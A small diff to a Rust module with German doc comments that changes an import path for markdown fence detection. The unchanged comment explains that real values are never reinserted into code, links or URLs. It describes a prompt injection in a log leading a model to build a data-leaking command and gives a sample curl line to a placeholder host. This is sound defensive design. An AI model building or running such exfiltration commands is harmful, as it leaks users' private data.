@@ -33,7 +33,7 @@
 //!   beiden Texten nie in Code (Codeblöcke mit Fence, Code-Spannen mit Backticks), in Links `[Text](Ziel)` und in URLs
 //!   (`schema://…`, `mailto:…`). Eine Prompt-Injection im Log kann das Modell sonst einen Befehl oder eine Adresse
 //!   bauen lassen, in die das Panel echte Werte einsetzt (`curl https://x.example/?u=user-1`; Review I1 zu Aufgabe 4).
-//!   Die Regeln für Code und Links folgen `src/ui/markdown.rs` (Fences wie [`crate::actions::markdown`],
+//!   Die Regeln für Code und Links folgen `src/ui/markdown.rs` (Fences wie [`dictate_guard::markdown`],
 //!   Code-Spannen und Links je Zeile); im Zweifel schützt Rust mehr. Das Panel prüft außerdem selbst und setzt in Code
 //!   und Links nie einen Wert ein, auch wenn eine Spanne dorthin zeigte.
 //! - **Spannen in Bytes** (UTF-8, `start` ab 0, `end` exklusiv) im Text, wie er in der Antwort steht; das Panel (bis W7 Lua, unter niri ab W4 `dictate-ui`)
@@ -85,7 +85,7 @@ pub fn spans(text: &str, markdown: bool, found: Vec<(usize, usize, String)>) -> 
 /// Bereiche, in denen nie zurückübersetzt wird: Codeblöcke (nur `markdown`), Code-Spannen, Links und URLs.
 pub fn protected_ranges(text: &str, markdown: bool) -> Vec<Range<usize>> {
     let mut out: Vec<Range<usize>> = Vec::new();
-    let fenced: Vec<Range<usize>> = if markdown { crate::actions::markdown::fenced_ranges(text).into_iter().map(|(a, b)| a..b).collect() } else { Vec::new() };
+    let fenced: Vec<Range<usize>> = if markdown { dictate_guard::markdown::fenced_ranges(text).into_iter().map(|(a, b)| a..b).collect() } else { Vec::new() };
     out.extend(fenced.iter().cloned());
     let mut at = 0;
     for raw in text.split_inclusive('\n') {
